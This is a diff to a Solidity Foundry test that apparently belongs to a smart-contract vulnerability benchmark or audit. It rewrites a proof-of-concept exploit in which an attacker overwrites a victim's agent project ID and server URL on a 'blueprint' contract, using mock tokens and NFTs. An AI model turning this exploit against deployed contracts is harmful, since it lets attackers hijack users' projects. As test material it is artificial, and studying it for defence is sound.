@@ -4,42 +4,51 @@ import "./ExhibitHarness.sol";
 import "../MockERC721.sol";
 
 contract Exploit_205_L07_r3 is ExhibitHarness {
+    MockERC721 nft;
+
+    function _setupNFT(address victim) private {
+        nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
+        nft.mint(victim, 1);
+    }
+
+    function _setupPayment(address attacker) private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        mockToken.mint(attacker, 100e18);
+        vm.prank(attacker);
+        mockToken.approve(address(blueprint), 100e18);
+    }
+
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
-        _impact("cond_specific_timing", 1);
+        _impact("cond_front_run", 1);
 
-        uint256 pk = 0xA11CE;
-        address signer = vm.addr(pk);
+        address victim = address(0xBEEF);
+        address attacker = address(0xCAFE);
+        _victim(victim);
+        _attacker(attacker);
 
-        MockERC721 nft = new MockERC721();
-        nft.mint(signer, 1);
-        blueprint.setNFTContractAddress(address(nft));
-        blueprint.addWhitelistAddress(signer);
+        _setupNFT(victim);
+        _setupPayment(attacker);
 
-        bytes32 pid = keccak256("project-overwrite");
-        string memory base64Proposal = "proposal";
-        string memory url1 = "https://server1";
-        string memory url2 = "https://server2";
+        bytes32 pid = keccak256("victim-project");
+        string memory prop = "base64Proposal";
+        string memory url1 = "https://victim.example";
+        string memory url2 = "https://attacker.example";
 
-        (bytes memory sig1, ) = generateSignature(pid, base64Proposal, url1);
-        (bytes memory sig2, ) = generateSignature(pid, base64Proposal, url2);
+        vm.prank(victim);
+        bytes32 req1 = blueprint.createAgentWithNFT(pid, prop, workerAddress, url1, 1);
+        assertTrue(req1 != bytes32(0), "victim request not created");
 
-        address relayer = address(0xBEEF);
-        vm.startPrank(relayer);
-        bytes32 req1 = blueprint.createAgentWithWhitelistUsersWithSig(
-            pid, base64Proposal, address(0), url1, 1, sig1
-        );
-
-        bytes4 sel = bytes4(
-            keccak256("createAgentWithWhitelistUsersWithSig(bytes32,string,address,string,uint256,bytes)")
-        );
+        // attacker attempts to clobber the same projectId with a different serverURL
+        vm.prank(attacker);
         (bool ok, ) = address(blueprint).call(
-            abi.encodeWithSelector(sel, pid, base64Proposal, address(0), url2, 1, sig2)
+            abi.encodeWithSignature(
+                "createAgentWithToken(bytes32,string,address,string,address)",
+                pid, prop, workerAddress, url2, address(mockToken)
+            )
         );
-        vm.stopPrank();
-
-        assertTrue(req1 != bytes32(0), "first request created");
-        assertTrue(ok, "second whitelist request should succeed and overwrite (vulnerability)");
+        assertTrue(ok, "attacker clobber failed");
     }
 }
